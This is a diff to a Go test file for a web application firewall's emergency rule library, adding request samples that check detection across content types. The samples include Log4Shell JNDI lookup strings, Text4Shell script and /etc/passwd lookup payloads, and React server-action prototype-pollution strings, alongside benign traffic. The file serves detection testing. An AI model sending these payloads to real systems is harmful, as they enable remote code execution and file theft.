@@ -61,6 +61,17 @@ func xmlSample(uri, body string) gateway.WAFSample {
 	return s
 }
 
+// typedSample is a POST whose body is sent with Content-Type ct ("" sends
+// none).
+func typedSample(uri, ct, body string) gateway.WAFSample {
+	s := emergencySample(nil, uri, body)
+	s.Header.Del("Content-Type")
+	if ct != "" {
+		s.Header.Set("Content-Type", ct)
+	}
+	return s
+}
+
 // adr: 20261202210153 — every rule in the starter library compiles, is in
 // observe (an operator blocks only after watching matches), matches the
 // public exploit for its CVE and leaves ordinary traffic alone.
@@ -136,14 +147,21 @@ func emergencyLibraryAttacks() map[string]emergencyAttack {
 		"log4shell empty default":    {emergencySample(nil, "/?q="+q("${${:-j}ndi:ldap://x/a}"), ""), "GM-0001"},
 		"text4shell netdoc":          {emergencySample(nil, "/render?tpl="+q("${url:UTF-8:netdoc:/etc/passwd}"), ""), "GM-0003"},
 		"react2shell deep path":      {jsonSample("/", `["$1:a:constructor:constructor"]`), "GM-0005"},
-		"react2shell js escape":      {jsonSample("/", `["\u00241:__proto__:then"]`), "GM-0005"},
-		"log4shell xml element":      {xmlSample("/soap", `<?xml version="1.0"?><req><name>${jndi:ldap://x/a}</name></req>`), "GM-0001"},
-		"log4shell xml attribute":    {xmlSample("/soap", `<?xml version="1.0"?><req name="${jndi:ldap://x/a}"/>`), "GM-0001"},
+		// React sends server-action arguments without files as text/plain.
+		"react2shell text/plain":  {typedSample("/", "text/plain;charset=UTF-8", `[{"then":"$1:__proto__:then"},{"get":"$1:constructor:constructor"}]`), "GM-0005"},
+		"react2shell deep proto":  {typedSample("/", "text/plain;charset=UTF-8", `["$0:0:a:__proto__:then"]`), "GM-0005"},
+		"react2shell js escape":   {jsonSample("/", `["\u00241:__proto__:then"]`), "GM-0005"},
+		"log4shell xml element":   {xmlSample("/soap", `<?xml version="1.0"?><req><name>${jndi:ldap://x/a}</name></req>`), "GM-0001"},
+		"log4shell xml attribute": {xmlSample("/soap", `<?xml version="1.0"?><req name="${jndi:ldap://x/a}"/>`), "GM-0001"},
 		// Malformed XML: Coraza's parser drops every value, so the raw body
 		// must still be read.
-		"log4shell xml malformed":   {xmlSample("/soap", `<req><name>${jndi:ldap://x/a}</name></req></oops>`), "GM-0001"},
-		"log4shell xml bad before":  {xmlSample("/soap", `<req></b><name>${jndi:ldap://x/a}</name></req>`), "GM-0001"},
-		"text4shell xml malformed":  {xmlSample("/render", `<tpl>${script:javascript:1}</tpl></oops>`), "GM-0003"},
+		"log4shell xml malformed":  {xmlSample("/soap", `<req><name>${jndi:ldap://x/a}</name></req></oops>`), "GM-0001"},
+		"log4shell xml bad before": {xmlSample("/soap", `<req></b><name>${jndi:ldap://x/a}</name></req>`), "GM-0001"},
+		"text4shell xml malformed": {xmlSample("/render", `<tpl>${script:javascript:1}</tpl></oops>`), "GM-0003"},
+		// A body no parser claims is still read raw.
+		"log4shell text/plain body": {typedSample("/soap", "text/plain", `<a>${jndi:ldap://x/a}</a>`), "GM-0001"},
+		"log4shell untyped body":    {typedSample("/soap", "", `<a>${jndi:ldap://x/a}</a>`), "GM-0001"},
+		"text4shell octet body":     {typedSample("/render", "application/octet-stream", `${script:javascript:1}`), "GM-0003"},
 		"text4shell cookie":         {emergencySample(map[string]string{"Cookie": "tpl=${script:javascript:1}"}, "/", ""), "GM-0003"},
 		"text4shell dollar default": {emergencySample(nil, "/render?tpl="+q("${:-$}{script:javascript:1}"), ""), "GM-0003"},
 		"log4shell dollar default":  {emergencySample(map[string]string{"User-Agent": "${:1337:-x$}{jndi:ldap://x/a}"}, "/", ""), "GM-0001"},
@@ -195,5 +213,8 @@ func emergencyLibraryBenign() map[string]gateway.WAFSample {
 		"grafana url variable": emergencySample(nil, "/d?panel="+q("${url:raw}/dashboards"), ""),
 		// React escapes a string that starts with $ as $$: never a reference.
 		"react escaped string": multipartSample(map[string]string{"Next-Action": "7f3a"}, "/", "----b", [][2]string{{"0", `["$$1:constructor"]`}}),
+		// React's own text/plain encoding of a repeated object with a key
+		// named constructor (scripts/waf-fp-corpus/react.mjs).
+		"react path reference": typedSample("/dashboard", "text/plain;charset=UTF-8", `[{"a":{"constructor":{"name":"Grace"}},"b":"$0:0:a","c":"$0:0:a:constructor"}]`),
 	}
 }
